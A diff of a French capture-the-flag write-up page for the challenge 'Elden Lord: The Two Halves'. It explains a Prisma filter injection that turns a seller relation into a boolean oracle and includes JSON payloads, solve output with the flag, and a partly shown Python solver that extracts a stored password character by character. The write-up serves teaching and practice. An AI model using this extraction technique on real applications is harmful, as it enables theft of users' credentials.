@@ -79,9 +79,10 @@
         <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
       </div>
       <h1>Elden Lord: The Two Halves</h1>
-      <p class="article-deck">Injection de filtre Prisma dans /api/filter : la relation seller transforme les objets en oracle booléen pour extraire le mot de passe de Radagon.</p>
+      <p class="article-deck" data-lang-deck="fr">Injection de filtre Prisma dans /api/filter : la relation seller transforme les objets en oracle booléen pour extraire le mot de passe de Radagon.</p>
+      <p class="article-deck" data-lang-deck="en" hidden>This is the same Elden Lord application as The Forge, but this challenge is independent and focuses on the merchants and the shop. The challenge text is already a nice description of the mechanism: a secret &quot;split in two&quot; that…</p>
       <div class="article-meta">
-        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>4 min read</span>
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>6 min read</span>
         
         <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
       </div>
@@ -93,15 +94,14 @@
 <aside class="article-side" aria-label="Table of contents">
   <div class="toc-card">
     <div class="toc-head"><span class="toc-dot"></span> On this page</div>
-    <ul class="toc-list"><li><a href="#contexte-et-enonce">Contexte et énoncé</a></li><li><a href="#analyse">Analyse</a></li><li><a href="#piege-startswith-like">Piège startsWith / LIKE</a></li><li><a href="#flag">Flag</a></li><li><a href="#pourquoi-ca-marche-lecons-debutant">Pourquoi ça marche / leçons débutant</a></li></ul>
-    <a class="toc-top" href="#top">Back to top ↑</a>
+    <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#un-filtre-prisma-expose-tel-quel">Un filtre Prisma exposé tel quel</a></li><li><a href="#un-oracle-booleen-via-la-relation-seller">Un oracle booléen via la relation seller</a></li><li><a href="#jokers-sql-et-encadrement-exact-des-prefixes">Jokers SQL et encadrement exact des préfixes</a></li><li><a href="#extraction-caractere-par-caractere">Extraction caractère par caractère</a></li><li><a href="#le-script-de-resolution">Le script de résolution</a></li><li><a href="#le-flag">Le flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-prisma-filter-exposed-as-is">A Prisma filter exposed as is</a></li><li><a href="#en-a-boolean-oracle-through-the-seller-relation">A boolean oracle through the seller relation</a></li><li><a href="#en-sql-wildcards-and-exact-prefix-bounds">SQL wildcards and exact prefix bounds</a></li><li><a href="#en-extracting-character-by-character">Extracting character by character</a></li><li><a href="#en-the-solution-script">The solution script</a></li><li><a href="#en-the-flag">The flag</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div>
   </div>
 </aside>
     <article class="prose" id="article">
       
 <details class="toc-mobile">
   <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
-  <ul class="toc-list"><li><a href="#contexte-et-enonce">Contexte et énoncé</a></li><li><a href="#analyse">Analyse</a></li><li><a href="#piege-startswith-like">Piège startsWith / LIKE</a></li><li><a href="#flag">Flag</a></li><li><a href="#pourquoi-ca-marche-lecons-debutant">Pourquoi ça marche / leçons débutant</a></li></ul>
+  <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#un-filtre-prisma-expose-tel-quel">Un filtre Prisma exposé tel quel</a></li><li><a href="#un-oracle-booleen-via-la-relation-seller">Un oracle booléen via la relation seller</a></li><li><a href="#jokers-sql-et-encadrement-exact-des-prefixes">Jokers SQL et encadrement exact des préfixes</a></li><li><a href="#extraction-caractere-par-caractere">Extraction caractère par caractère</a></li><li><a href="#le-script-de-resolution">Le script de résolution</a></li><li><a href="#le-flag">Le flag</a></li></ul></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-a-prisma-filter-exposed-as-is">A Prisma filter exposed as is</a></li><li><a href="#en-a-boolean-oracle-through-the-seller-relation">A boolean oracle through the seller relation</a></li><li><a href="#en-sql-wildcards-and-exact-prefix-bounds">SQL wildcards and exact prefix bounds</a></li><li><a href="#en-extracting-character-by-character">Extracting character by character</a></li><li><a href="#en-the-solution-script">The solution script</a></li><li><a href="#en-the-flag">The flag</a></li></ul></div>
 </details>
       
 <div class="flag-panel is-solved">
@@ -111,24 +111,21 @@
     <button class="flag-copy" type="button" data-copy="shellmates{5a7390f597380ac8de3c62da69ec5623}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
   </div>
 </div>
-      <div class="article-body">
-      <h2 id="contexte-et-enonce">Contexte et énoncé</h2>
+      <div class="article-body" data-lang-body="fr">
 <blockquote>
 <p>The Golden Order sundered Marika and Radagon, and swore their secret could never be read.
 A patient merchant&rsquo;s ledger will whisper it back to thee, one letter at a time.</p>
 </blockquote>
-<p><strong>Auteur :</strong> al coach<br>
-<strong>Service :</strong> https://web-elden-lord.challenges.bsides.shellmates.club</p>
-<p>Même application Elden Lord que <em>The Forge</em>, mais cette épreuve est indépendante et se concentre sur les marchands et la boutique.</p>
-<h2 id="analyse">Analyse</h2>
-<p>Dans <code>/shop</code> / <code>/roundtable</code>, le front charge les objets via :</p>
+<p>C&rsquo;est la même application Elden Lord que <em>The Forge</em>, mais cette épreuve est indépendante et se concentre sur les marchands et la boutique. Le texte de l&rsquo;énoncé est déjà une jolie description du mécanisme : un secret « divisé en deux » que l&rsquo;on va faire parler un caractère à la fois via le registre d&rsquo;un marchand.</p>
+<h2 id="un-filtre-prisma-expose-tel-quel">Un filtre Prisma exposé tel quel</h2>
+<p>Dans <code>/shop</code> et <code>/roundtable</code>, le front récupère les objets avec un appel de ce genre :</p>
 <div class="code-block" data-lang="js"><div class="code-head"><span class="code-lang">js</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nx">$</span><span class="p">.</span><span class="nx">ajax</span><span class="p">({</span>
 <span class="w">  </span><span class="nx">url</span><span class="o">:</span><span class="w"> </span><span class="s2">&quot;/api/filter&quot;</span><span class="p">,</span>
 <span class="w">  </span><span class="nx">method</span><span class="o">:</span><span class="w"> </span><span class="s2">&quot;POST&quot;</span><span class="p">,</span>
 <span class="w">  </span><span class="nx">contentType</span><span class="o">:</span><span class="w"> </span><span class="s2">&quot;application/json&quot;</span><span class="p">,</span>
 <span class="w">  </span><span class="nx">data</span><span class="o">:</span><span class="w"> </span><span class="nb">JSON</span><span class="p">.</span><span class="nx">stringify</span><span class="p">({</span><span class="w"> </span><span class="nx">filter</span><span class="o">:</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nx">where</span><span class="o">:</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="p">}</span><span class="w"> </span><span class="p">}</span><span class="w"> </span><span class="p">})</span>
 <span class="p">});</span></code></pre></div>
-<p>Le serveur applique ce <code>where</code> directement à une requête Prisma sur le modèle <code>Item</code> (le handler renvoie une erreur générique « The merchant cannot make sense of that request. » pour un filtre invalide). Les objets renvoyés ont un champ <code>sellerId</code>, et l&rsquo;endpoint détail <code>/api/item/ER-006</code> montre une relation <code>seller</code> :</p>
+<p>Le serveur prend le <code>where</code> fourni et l&rsquo;applique directement à une requête Prisma sur le modèle <code>Item</code>. Quand le filtre est invalide, le handler renvoie une erreur générique : « The merchant cannot make sense of that request. ». Les objets renvoyés portent un champ <code>sellerId</code>, et l&rsquo;endpoint de détail <code>/api/item/ER-006</code> expose en plus une relation <code>seller</code> :</p>
 <div class="code-block" data-lang="json"><div class="code-head"><span class="code-lang">json</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">{</span>
 <span class="w">  </span><span class="nt">&quot;id&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;ER-006&quot;</span><span class="p">,</span>
 <span class="w">  </span><span class="nt">&quot;name&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;Elden Lord&#39;s Greatsword&quot;</span><span class="p">,</span>
@@ -137,24 +134,23 @@ A patient merchant&rsquo;s ledger will whisper it back to thee, one letter at a 
 <span class="w">  </span><span class="nt">&quot;sellerId&quot;</span><span class="p">:</span><span class="w"> </span><span class="mi">6</span><span class="p">,</span>
 <span class="w">  </span><span class="nt">&quot;seller&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="nt">&quot;username&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;Radagon, the Elden Lord&quot;</span><span class="w"> </span><span class="p">}</span>
 <span class="p">}</span></code></pre></div>
-<p>Le vendeur d&rsquo;ER-006 est donc <strong>Radagon</strong> (<code>sellerId = 6</code>), et la description (« pour ceux qui savent demander ») invite clairement à interroger le filtre.</p>
-<p>On peut utiliser les filtres de relation Prisma dans <code>where</code> :</p>
+<p>Le vendeur d&rsquo;ER-006 est donc <strong>Radagon</strong> (<code>sellerId = 6</code>), et sa description (« pour ceux qui savent demander ») invite clairement à interroger le filtre. Les autres marchands accessibles sont Kalé, Patches, Roderika, Varre et Twin Maiden Husks.</p>
+<p>L&rsquo;énumération des champs du modèle <code>Seller</code> avec l&rsquo;oracle donne <code>id</code>, <code>username</code>, <code>email</code> et <code>password</code>. Pour Radagon, on connaît déjà <code>username = "Radagon, the Elden Lord"</code> et <code>email = "radagon@shellmates.ctf"</code> ; seul le <code>password</code> reste caché.</p>
+<h2 id="un-oracle-booleen-via-la-relation-seller">Un oracle booléen via la relation seller</h2>
+<p>Puisque <code>where</code> est libre, on peut utiliser les filtres de relation de Prisma :</p>
 <div class="code-block" data-lang="json"><div class="code-head"><span class="code-lang">json</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">{</span><span class="nt">&quot;filter&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="nt">&quot;where&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="nt">&quot;seller&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="nt">&quot;is&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="nt">&quot;password&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="nt">&quot;startsWith&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;5&quot;</span><span class="p">}}}}}}</span></code></pre></div>
-<p>La réponse contient les objets dont le vendeur satisfait la condition (donc une liste non vide = condition vraie, liste vide = condition fausse). C&rsquo;est un <strong>oracle booléen</strong> : même si l&rsquo;API ne renvoie jamais les champs <code>seller</code> (elle ne renvoie que les champs <code>Item</code>), on peut tester n&rsquo;importe quelle condition sur les champs du vendeur.</p>
-<p>Champs du modèle <code>Seller</code> découverts par énumération avec l&rsquo;oracle : <code>id</code>, <code>username</code>, <code>email</code>, <code>password</code>. Les valeurs connues pour Radagon : username = <code>Radagon, the Elden Lord</code>, email = <code>radagon@shellmates.ctf</code>, et <strong><code>password</code> caché</strong>.</p>
-<h2 id="piege-startswith-like">Piège <code>startsWith</code> / <code>LIKE</code></h2>
-<p>Attention : dans SQLite, les filtres <code>startsWith</code>/<code>contains</code> de Prisma sont traduits en <code>LIKE</code> et les caractères <code>%</code> et <code>_</code> sont des jokers. Tester <code>startsWith: "_"</code> renvoie vrai pour tous les vendeurs (n&rsquo;importe quel premier caractère), et un préfixe contenant <code>_</code> peut matcher n&rsquo;importe quoi. De même, <code>LIKE</code> est insensible à la casse sur l&rsquo;ASCII.</p>
-<p>Pour une extraction fiable, on a utilisé les opérateurs de comparaison lexicographique <strong><code>gte</code>/<code>lt</code></strong> avec un encadrement exact de préfixe :</p>
+<p>La réponse contient les objets dont le vendeur satisfait la condition : une liste non vide signifie que la condition est vraie, une liste vide qu&rsquo;elle est fausse. Même si l&rsquo;API ne renvoie jamais les champs <code>seller</code> dans les résultats du filtre (elle ne renvoie que les champs <code>Item</code>), on peut donc tester n&rsquo;importe quelle condition sur les champs du vendeur. C&rsquo;est un <strong>oracle booléen</strong> parfait.</p>
+<h2 id="jokers-sql-et-encadrement-exact-des-prefixes">Jokers SQL et encadrement exact des préfixes</h2>
+<p>Attention cependant aux opérateurs textuels de Prisma : dans SQLite, <code>startsWith</code> et <code>contains</code> sont traduits en <code>LIKE</code>, où <code>%</code> et <code>_</code> sont des jokers. Tester <code>startsWith: "_"</code> renvoie vrai pour tous les vendeurs, puisque n&rsquo;importe quel premier caractère correspond, et un préfixe contenant <code>_</code> peut matcher n&rsquo;importe quoi. De plus, <code>LIKE</code> est insensible à la casse sur l&rsquo;ASCII. Autant dire que <code>startsWith</code> est trompeur pour une extraction fiable.</p>
+<p>On passe donc aux opérateurs de comparaison lexicographique <code>gte</code>/<code>lt</code>, avec un encadrement exact de préfixe :</p>
 <ul>
-<li>pour un préfixe <code>P</code>, les chaînes commençant par <code>P</code> sont dans <code>[P, next_prefix(P))</code> où <code>next_prefix(P)</code> incrémente le dernier caractère (avec retenue) ;</li>
-<li>pour tester si le caractère suivant est ≥ <code>c</code>, on filtre :</li>
+<li>pour un préfixe <code>P</code>, les chaînes commençant par <code>P</code> sont exactement dans l&rsquo;intervalle <code>[P, next_prefix(P))</code>, où <code>next_prefix(P)</code> incrémente le dernier caractère en gérant la retenue ;</li>
+<li>pour tester si le caractère suivant est supérieur ou égal à <code>c</code>, on filtre sur :</li>
 </ul>
 <div class="code-block" data-lang="json"><div class="code-head"><span class="code-lang">json</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">{</span><span class="nt">&quot;seller&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="nt">&quot;is&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="nt">&quot;password&quot;</span><span class="p">:</span><span class="w"> </span><span class="p">{</span><span class="nt">&quot;gte&quot;</span><span class="p">:</span><span class="w"> </span><span class="s2">&quot;P&quot;</span><span class="w"> </span><span class="err">+</span><span class="w"> </span><span class="err">c</span><span class="p">,</span><span class="w"> </span><span class="nt">&quot;lt&quot;</span><span class="p">:</span><span class="w"> </span><span class="kc">ne</span><span class="err">x</span><span class="kc">t</span><span class="err">_pre</span><span class="kc">f</span><span class="err">ix(P)</span><span class="p">}}}}</span></code></pre></div>
-<ul>
-<li>on fait une recherche binaire sur le code ASCII du caractère suivant ;</li>
-<li>on vérifie la fin de chaîne avec <code>{"equals": P}</code> et on contrôle qu&rsquo;aucune chaîne plus longue ne commence par <code>P</code> avec <code>{"gte": P, "gt": P, "lt": next_prefix(P)}</code>.</li>
-</ul>
-<p>Le script <code>challenges/web/elden-lord-the-two-halves/solve.py</code> implémente cette extraction sur <code>sellerId = 6</code> (Radagon). Sortie réelle abrégée :</p>
+<p>On fait alors une recherche binaire sur le code ASCII du caractère suivant. Pour savoir si l&rsquo;on est arrivé à la fin de la chaîne, on teste <code>{"equals": P}</code>, et on vérifie qu&rsquo;aucune chaîne plus longue ne commence par <code>P</code> avec <code>{"gte": P, "gt": P, "lt": next_prefix(P)}</code>.</p>
+<h2 id="extraction-caractere-par-caractere">Extraction caractère par caractère</h2>
+<p>Le script <code>challenges/web/elden-lord-the-two-halves/solve.py</code> crée un compte joueur (nécessaire pour <code>/api/filter</code>), puis applique cette extraction sur <code>sellerId = 6</code> (Radagon). La sortie réelle, abrégée, ressemble à ceci :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>  &#39;5&#39;
   &#39;5a&#39;
   &#39;5a7&#39;
@@ -162,18 +158,220 @@ A patient merchant&rsquo;s ledger will whisper it back to thee, one letter at a 
   &#39;5a7390f597380ac8de3c62da69ec5623&#39;
 [+] secret extrait: 5a7390f597380ac8de3c62da69ec5623 (32 caractères)
 [+] FLAG: shellmates{5a7390f597380ac8de3c62da69ec5623}</code></pre></div>
-<p>Vérification par recoupement : le champ <code>password</code> de Radagon est exactement cette chaîne de 32 caractères hexadécimaux (les requêtes <code>equals</code> correspondantes renvoient l&rsquo;objet ER-006, et <code>gt</code> renvoie 0). À noter que les mots de passe des autres vendeurs accessibles (Kalé, Patches, Roderika, Varre, Twin Maiden Husks) font 16 caractères hexadécimaux, alors que celui de Radagon en fait 32 : c&rsquo;est le secret spécial de l&rsquo;épreuve, en deux moitiés de 16 caractères (« The Two Halves » / Marika et Radagon).</p>
-<p>Le flag est le format standard autour de cette valeur secrète :</p>
+<p>Le champ <code>password</code> de Radagon fait exactement 32 caractères hexadécimaux. La vérification est immédiate : les requêtes <code>equals</code> correspondantes renvoient l&rsquo;objet ER-006, tandis que <code>gt</code> renvoie 0. À noter que les mots de passe des autres vendeurs accessibles (Kalé, Patches, Roderika, Varre, Twin Maiden Husks) font 16 caractères hexadécimaux, alors que celui de Radagon en fait 32 : c&rsquo;est le secret spécial de l&rsquo;épreuve, en deux moitiés de 16 caractères, d&rsquo;où le titre <em>The Two Halves</em> et la référence à Marika et Radagon.</p>
+<h2 id="le-script-de-resolution">Le script de résolution</h2>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;Elden Lord: The Two Halves (id 116) — solveur.</span>
+
+<span class="sd">Le filtre des marchands POST /api/filter applique le `where` Prisma fourni au</span>
+<span class="sd">modèle Item. La relation `seller` permet de tester les champs du vendeur</span>
+<span class="sd">(vendeur Radagon = sellerId 6) sans jamais les recevoir dans la réponse :</span>
+<span class="sd">c&#39;est un oracle booleen (la réponse est non vide si la condition matche).</span>
+<span class="sd">On extrait le champ password de Radagon caractère par caractère par recherche</span>
+<span class="sd">binaire (opérateurs gte/lt avec borne de préfixe), sans jamais utiliser</span>
+<span class="sd">startsWith (LIKE), et on obtient le secret : 32 caractères hexadécimaux.</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">requests</span><span class="o">,</span><span class="w"> </span><span class="nn">urllib3</span><span class="o">,</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">time</span>
+<span class="n">urllib3</span><span class="o">.</span><span class="n">disable_warnings</span><span class="p">()</span>
+
+<span class="n">BASE</span> <span class="o">=</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="k">else</span> <span class="s2">&quot;https://web-elden-lord.challenges.bsides.shellmates.club&quot;</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">s</span> <span class="o">=</span> <span class="n">requests</span><span class="o">.</span><span class="n">Session</span><span class="p">();</span> <span class="n">s</span><span class="o">.</span><span class="n">verify</span> <span class="o">=</span> <span class="kc">False</span><span class="p">;</span> <span class="n">s</span><span class="o">.</span><span class="n">headers</span><span class="o">.</span><span class="n">update</span><span class="p">({</span><span class="s2">&quot;Connection&quot;</span><span class="p">:</span> <span class="s2">&quot;close&quot;</span><span class="p">})</span>
+    <span class="k">def</span><span class="w"> </span><span class="nf">req</span><span class="p">(</span><span class="n">method</span><span class="p">,</span> <span class="n">path</span><span class="p">,</span> <span class="o">**</span><span class="n">kw</span><span class="p">):</span>
+        <span class="n">last</span> <span class="o">=</span> <span class="kc">None</span>
+        <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">20</span><span class="p">):</span>
+            <span class="k">try</span><span class="p">:</span>
+                <span class="k">return</span> <span class="n">s</span><span class="o">.</span><span class="n">request</span><span class="p">(</span><span class="n">method</span><span class="p">,</span> <span class="n">BASE</span> <span class="o">+</span> <span class="n">path</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">15</span><span class="p">,</span> <span class="o">**</span><span class="n">kw</span><span class="p">)</span>
+            <span class="k">except</span> <span class="ne">Exception</span> <span class="k">as</span> <span class="n">e</span><span class="p">:</span>
+                <span class="n">last</span> <span class="o">=</span> <span class="n">e</span><span class="p">;</span> <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mf">0.25</span> <span class="o">*</span> <span class="p">(</span><span class="n">i</span> <span class="o">+</span> <span class="mi">1</span><span class="p">))</span>
+        <span class="k">raise</span> <span class="n">last</span>
+    <span class="c1"># Compte joueur requis pour /api/filter (inscription puis login auto).</span>
+    <span class="kn">import</span><span class="w"> </span><span class="nn">secrets</span><span class="o">,</span><span class="w"> </span><span class="nn">json</span>
+    <span class="n">u</span> <span class="o">=</span> <span class="s2">&quot;tarn&quot;</span> <span class="o">+</span> <span class="n">secrets</span><span class="o">.</span><span class="n">token_hex</span><span class="p">(</span><span class="mi">3</span><span class="p">);</span> <span class="n">pw</span> <span class="o">=</span> <span class="s2">&quot;Password123&quot;</span><span class="p">;</span> <span class="n">em</span> <span class="o">=</span> <span class="n">u</span> <span class="o">+</span> <span class="s2">&quot;@x.com&quot;</span>
+    <span class="n">req</span><span class="p">(</span><span class="s2">&quot;POST&quot;</span><span class="p">,</span> <span class="s2">&quot;/register&quot;</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="p">{</span><span class="s2">&quot;username&quot;</span><span class="p">:</span> <span class="n">u</span><span class="p">,</span> <span class="s2">&quot;email&quot;</span><span class="p">:</span> <span class="n">em</span><span class="p">,</span> <span class="s2">&quot;password&quot;</span><span class="p">:</span> <span class="n">pw</span><span class="p">})</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] compte créé:&quot;</span><span class="p">,</span> <span class="n">u</span><span class="p">)</span>
+
+    <span class="k">def</span><span class="w"> </span><span class="nf">oracle</span><span class="p">(</span><span class="n">cond</span><span class="p">):</span>
+        <span class="n">where</span> <span class="o">=</span> <span class="p">{</span><span class="s2">&quot;sellerId&quot;</span><span class="p">:</span> <span class="mi">6</span><span class="p">,</span> <span class="s2">&quot;seller&quot;</span><span class="p">:</span> <span class="p">{</span><span class="s2">&quot;is&quot;</span><span class="p">:</span> <span class="p">{</span><span class="s2">&quot;password&quot;</span><span class="p">:</span> <span class="n">cond</span><span class="p">}}}</span>
+        <span class="n">r</span> <span class="o">=</span> <span class="n">req</span><span class="p">(</span><span class="s2">&quot;POST&quot;</span><span class="p">,</span> <span class="s2">&quot;/api/filter&quot;</span><span class="p">,</span> <span class="n">json</span><span class="o">=</span><span class="p">{</span><span class="s2">&quot;filter&quot;</span><span class="p">:</span> <span class="p">{</span><span class="s2">&quot;where&quot;</span><span class="p">:</span> <span class="n">where</span><span class="p">}})</span>
+        <span class="k">if</span> <span class="n">r</span><span class="o">.</span><span class="n">status_code</span> <span class="o">!=</span> <span class="mi">200</span><span class="p">:</span>
+            <span class="k">raise</span> <span class="ne">RuntimeError</span><span class="p">((</span><span class="n">r</span><span class="o">.</span><span class="n">status_code</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="p">[:</span><span class="mi">200</span><span class="p">]))</span>
+        <span class="k">return</span> <span class="nb">len</span><span class="p">(</span><span class="n">r</span><span class="o">.</span><span class="n">json</span><span class="p">())</span> <span class="o">&gt;</span> <span class="mi">0</span>
+
+    <span class="k">def</span><span class="w"> </span><span class="nf">next_prefix</span><span class="p">(</span><span class="n">p</span><span class="p">):</span>
+        <span class="n">arr</span> <span class="o">=</span> <span class="nb">list</span><span class="p">(</span><span class="n">p</span><span class="p">)</span>
+        <span class="k">while</span> <span class="n">arr</span><span class="p">:</span>
+            <span class="n">c</span> <span class="o">=</span> <span class="nb">ord</span><span class="p">(</span><span class="n">arr</span><span class="p">[</span><span class="o">-</span><span class="mi">1</span><span class="p">])</span>
+            <span class="k">if</span> <span class="n">c</span> <span class="o">&lt;</span> <span class="mh">0x10FFFF</span><span class="p">:</span>
+                <span class="n">arr</span><span class="p">[</span><span class="o">-</span><span class="mi">1</span><span class="p">]</span> <span class="o">=</span> <span class="nb">chr</span><span class="p">(</span><span class="n">c</span> <span class="o">+</span> <span class="mi">1</span><span class="p">);</span> <span class="k">return</span> <span class="s2">&quot;&quot;</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">arr</span><span class="p">)</span>
+            <span class="n">arr</span><span class="o">.</span><span class="n">pop</span><span class="p">()</span>
+        <span class="k">return</span> <span class="kc">None</span>
+
+    <span class="k">def</span><span class="w"> </span><span class="nf">ge</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="n">ch</span><span class="p">):</span>
+        <span class="n">cond</span> <span class="o">=</span> <span class="p">{</span><span class="s2">&quot;gte&quot;</span><span class="p">:</span> <span class="n">p</span> <span class="o">+</span> <span class="n">ch</span><span class="p">};</span> <span class="n">up</span> <span class="o">=</span> <span class="n">next_prefix</span><span class="p">(</span><span class="n">p</span><span class="p">)</span>
+        <span class="k">if</span> <span class="n">up</span><span class="p">:</span> <span class="n">cond</span><span class="p">[</span><span class="s2">&quot;lt&quot;</span><span class="p">]</span> <span class="o">=</span> <span class="n">up</span>
+        <span class="k">return</span> <span class="n">oracle</span><span class="p">(</span><span class="n">cond</span><span class="p">)</span>
+
+    <span class="n">p</span> <span class="o">=</span> <span class="s2">&quot;&quot;</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] extraction du champ seller(6).password...&quot;</span><span class="p">)</span>
+    <span class="k">while</span> <span class="nb">len</span><span class="p">(</span><span class="n">p</span><span class="p">)</span> <span class="o">&lt;</span> <span class="mi">64</span><span class="p">:</span>
+        <span class="k">if</span> <span class="n">p</span> <span class="ow">and</span> <span class="n">oracle</span><span class="p">({</span><span class="s2">&quot;equals&quot;</span><span class="p">:</span> <span class="n">p</span><span class="p">}):</span>
+            <span class="k">break</span>
+        <span class="n">cond</span> <span class="o">=</span> <span class="p">{</span><span class="s2">&quot;gte&quot;</span><span class="p">:</span> <span class="n">p</span><span class="p">,</span> <span class="s2">&quot;gt&quot;</span><span class="p">:</span> <span class="n">p</span><span class="p">};</span> <span class="n">up</span> <span class="o">=</span> <span class="n">next_prefix</span><span class="p">(</span><span class="n">p</span><span class="p">)</span>
+        <span class="k">if</span> <span class="n">up</span><span class="p">:</span> <span class="n">cond</span><span class="p">[</span><span class="s2">&quot;lt&quot;</span><span class="p">]</span> <span class="o">=</span> <span class="n">up</span>
+        <span class="k">if</span> <span class="ow">not</span> <span class="n">oracle</span><span class="p">(</span><span class="n">cond</span><span class="p">):</span> <span class="k">break</span>
+        <span class="c1"># On sait que le secret est hexadécimal (on vérifie dynamiquement).</span>
+        <span class="n">lo</span><span class="p">,</span> <span class="n">hi</span> <span class="o">=</span> <span class="mi">32</span><span class="p">,</span> <span class="mi">126</span>
+        <span class="c1"># recherche binaire sur les codes ASCII imprimables</span>
+        <span class="k">if</span> <span class="ow">not</span> <span class="n">ge</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="nb">chr</span><span class="p">(</span><span class="n">lo</span><span class="p">)):</span>
+            <span class="k">raise</span> <span class="ne">RuntimeError</span><span class="p">(</span><span class="s2">&quot;caractère hors ASCII imprimable&quot;</span><span class="p">)</span>
+        <span class="k">while</span> <span class="n">lo</span> <span class="o">&lt;</span> <span class="n">hi</span><span class="p">:</span>
+            <span class="n">mid</span> <span class="o">=</span> <span class="p">(</span><span class="n">lo</span> <span class="o">+</span> <span class="n">hi</span> <span class="o">+</span> <span class="mi">1</span><span class="p">)</span> <span class="o">//</span> <span class="mi">2</span>
+            <span class="k">if</span> <span class="n">ge</span><span class="p">(</span><span class="n">p</span><span class="p">,</span> <span class="nb">chr</span><span class="p">(</span><span class="n">mid</span><span class="p">)):</span> <span class="n">lo</span> <span class="o">=</span> <span class="n">mid</span>
+            <span class="k">else</span><span class="p">:</span> <span class="n">hi</span> <span class="o">=</span> <span class="n">mid</span> <span class="o">-</span> <span class="mi">1</span>
+        <span class="n">p</span> <span class="o">+=</span> <span class="nb">chr</span><span class="p">(</span><span class="n">lo</span><span class="p">)</span>
+        <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;  </span><span class="si">{</span><span class="n">p</span><span class="si">!r}</span><span class="s2">&quot;</span><span class="p">,</span> <span class="n">flush</span><span class="o">=</span><span class="kc">True</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[+] secret extrait:&quot;</span><span class="p">,</span> <span class="n">p</span><span class="p">,</span> <span class="sa">f</span><span class="s2">&quot;(</span><span class="si">{</span><span class="nb">len</span><span class="p">(</span><span class="n">p</span><span class="p">)</span><span class="si">}</span><span class="s2"> caractères)&quot;</span><span class="p">)</span>
+    <span class="n">flag</span> <span class="o">=</span> <span class="s2">&quot;shellmates{&quot;</span> <span class="o">+</span> <span class="n">p</span> <span class="o">+</span> <span class="s2">&quot;}&quot;</span>
